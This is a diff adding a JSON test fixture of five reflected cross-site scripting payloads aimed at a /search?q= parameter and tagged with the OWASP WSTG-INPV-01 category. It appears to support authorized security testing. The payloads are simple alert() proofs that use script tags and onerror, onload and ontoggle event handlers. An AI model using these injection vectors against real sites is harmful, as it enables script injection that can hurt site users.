@@ -1,0 +1,37 @@
+[
+  {
+    "id": "XSS-REF-01",
+    "category": "Reflected XSS (WSTG-INPV-01)",
+    "target": "/search?q=",
+    "payload": "<script>alert('XSS-REF-01')</script>",
+    "description": "Basic script tag reflected in search heading"
+  },
+  {
+    "id": "XSS-REF-02",
+    "category": "Reflected XSS (WSTG-INPV-01)",
+    "target": "/search?q=",
+    "payload": "<img src=x onerror=alert('XSS-REF-02')>",
+    "description": "Image onerror event handler"
+  },
+  {
+    "id": "XSS-REF-03",
+    "category": "Reflected XSS (WSTG-INPV-01)",
+    "target": "/search?q=",
+    "payload": "<svg onload=alert('XSS-REF-03')>",
+    "description": "SVG onload event handler"
+  },
+  {
+    "id": "XSS-REF-04",
+    "category": "Reflected XSS (WSTG-INPV-01)",
+    "target": "/search?q=",
+    "payload": "<body onload=alert('XSS-REF-04')>",
+    "description": "Body onload event handler"
+  },
+  {
+    "id": "XSS-REF-05",
+    "category": "Reflected XSS (WSTG-INPV-01)",
+    "target": "/search?q=",
+    "payload": "<details open ontoggle=alert('XSS-REF-05')>",
+    "description": "HTML5 details ontoggle event handler"
+  }
+]
